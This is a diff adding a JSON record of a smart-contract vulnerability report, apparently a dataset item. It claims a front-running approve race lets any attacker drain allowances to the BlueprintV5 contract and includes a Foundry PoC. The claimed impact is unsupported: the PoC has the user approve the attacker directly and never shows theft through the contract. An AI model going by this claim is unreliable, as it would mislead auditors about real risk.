@@ -1,0 +1,50 @@
+{
+ "report_id": "9104",
+ "claimed_severity": "High",
+ "title": "Front-runnable ERC20 allowance in Payment.payWithERC20 allows attacker to drain user funds via approve/transferFrom race",
+ "target_contracts": [
+  "Payment",
+  "BlueprintCore",
+  "Blueprint",
+  "BlueprintV5"
+ ],
+ "target_functions": [
+  "payWithERC20",
+  "userTopUp",
+  "createAgent",
+  "updateWorkerDeploymentConfigCommon",
+  "setCreateAgentTokenCost",
+  "setUpdateCreateAgentTokenCost",
+  "addPaymentAddress"
+ ],
+ "preconditions": [
+  "User has a non-zero ERC20 allowance to the BlueprintV5 contract",
+  "The token is enabled via Blueprint.addPaymentAddress and has a cost set via setCreateAgentTokenCost or setUpdateCreateAgentTokenCost",
+  "User submits an approve transaction to change the allowance (e.g. after a cost update)",
+  "ERC20 token follows standard approve/transferFrom semantics as MockERC20 does"
+ ],
+ "attacker_capabilities": [
+  "Can observe the mempool and front-run pending transactions",
+  "Any EOA / arbitrary attacker address"
+ ],
+ "attack_steps": [
+  "User approves the BlueprintV5 contract for 1000 tokens",
+  "User calls BlueprintCore.userTopUp with 100 tokens; Payment.payWithERC20 pulls 100 tokens to feeCollectionWalletAddress, leaving 900 tokens of allowance",
+  "User decides to increase the allowance to 2000 and submits approve(2000)",
+  "Attacker front-runs the approve with transferFrom(user, attacker, 900)",
+  "User's approve lands after the attacker has already taken 900 tokens"
+ ],
+ "claimed_impact": "An attacker can front-run a user's allowance update and spend the residual ERC20 allowance, draining the user's approved tokens; the race can be repeated on every allowance update, so the user can lose the full approved amount.",
+ "impact_type": "fund_loss",
+ "has_coded_poc": true,
+ "coded_poc": "// SPDX-License-Identifier: MIT\npragma solidity ^0.8.26;\n\nimport {BlueprintTest} from \"./BlueprintV5.t.sol\";\n\ncontract ApproveRacePoC is BlueprintTest {\n    function test_ApproveRaceOnMockToken() public {\n        address user = address(0xBEEF);\n        address attacker = address(0xCAFE);\n\n        mockToken.mint(user, 1000e18);\n\n        vm.prank(user);\n        mockToken.approve(attacker, 100e18);\n\n        // User wants to increase the allowance to 200e18.\n        // Attacker front-runs the approve(200e18) and spends the old 100e18.\n        vm.prank(attacker);\n        mockToken.transferFrom(user, attacker, 100e18);\n\n        vm.prank(user);\n        mockToken.approve(attacker, 200e18);\n\n        assertEq(mockToken.balanceOf(attacker), 100e18);\n    }\n\n    function test_ResidualAllowanceAfterUserTopUp() public {\n        address user = address(0xBEEF);\n\n        mockToken.mint(user, 1000e18);\n        vm.prank(user);\n        mockToken.approve(address(blueprint), 1000e18);\n\n        blueprint.addPaymentAddress(address(mockToken));\n        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);\n\n        vm.prank(user);\n        blueprint.userTopUp(address(mockToken), 100e18);\n\n        // The contract pulled 100e18, leaving 900e18 of residual allowance.\n        assertEq(mockToken.allowance(user, address(blueprint)), 900e18);\n    }\n}",
+ "report_functions": [
+  "addPaymentAddress",
+  "createAgent",
+  "payWithERC20",
+  "setCreateAgentTokenCost",
+  "setUpdateCreateAgentTokenCost",
+  "updateWorkerDeploymentConfigCommon",
+  "userTopUp"
+ ]
+}
